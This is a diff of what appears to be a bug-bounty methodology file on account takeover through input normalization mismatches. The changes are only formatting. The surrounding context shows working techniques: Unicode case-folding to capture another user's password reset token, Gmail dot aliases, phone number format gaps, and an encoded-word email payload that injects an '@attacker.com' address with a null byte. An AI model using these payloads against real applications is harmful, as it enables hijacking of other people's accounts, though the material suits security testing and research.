@@ -23,7 +23,7 @@ Input normalization mismatches between app components are reliable ATO source. C
 Some Unicode normalization routines perform case folding mapping non-ASCII characters to ASCII equivalents. If app lowercases user-supplied email for DB lookup but sends reset token to supplied (non-lowercased) address, attacker can register Unicode variant that folds to victim's email and receive victim's reset token.
 
 | Unicode Char | Code Point | Lowercases/Folds To |
-|---|---|---|
+| ---|---|---|
 | `ı` (dotless i) | U+0131 | `i` |
 | `İ` (dotted capital I) | U+0130 | `i` |
 | `ſ` (long s) | U+017F | `s` |
@@ -68,6 +68,7 @@ for cp in range(0x10000):
 ```
 
 **Conditions required:**
+
 - Email provider must allow Unicode in local part (before `@`)
 - Unicode in domain part (e.g., `gmaıl.com`) typically blocked by outgoing mail servers — limit attacks to local part
 
@@ -216,6 +217,7 @@ Attack chain (Punycode → CSS injection → CSRF → RCE):
 4. **Exploit**: Construct full email splitting attack
 
 **Detection notes:**
+
 - Ruby Mail gem (508M+ downloads) parses encoded-word incl. UTF-7 charset
 - Null byte (`=00`) terminates SMTP `RCPT TO` after injected address
 - Domain-based access control via email (IdP, SSO, Zero Trust) is highest-impact target
@@ -255,6 +257,7 @@ recollapse -i "+15551234567" -e unicode
 Gmail ignores dots: `victim@gmail.com` == `v.ictim@gmail.com`. App not normalizing email addresses treats these as distinct accounts.
 
 **Attack flow:**
+
 1. Find target using Gmail
 2. Register `v.ictim@gmail.com` on target platform
 3. Both accounts receive mail at same Gmail inbox
@@ -305,11 +308,13 @@ Apps trimming whitespace during password reset but not during registration → c
 4. Attempt to use received token on victim's account
 
 **Confirming Phone Number Normalization Gap:**
+
 1. Register w/ standard format `+15551234567`
 2. Register again w/ `015551234567` — if accepted (not "already used"), gap exists
 3. Both SMS arrive at same phone → gap confirmed
 
 **Confirming Email Parser Discrepancies:**
+
 1. Send encoded-word probe: `=?utf-8?q?=41=42=43collab?=@target.example.com`
 2. Watch oast.pro for SMTP interaction showing decoded address
 3. If decoded: escalate to full `@` injection via `=?x?q?=40attacker.com=3e=00?=`
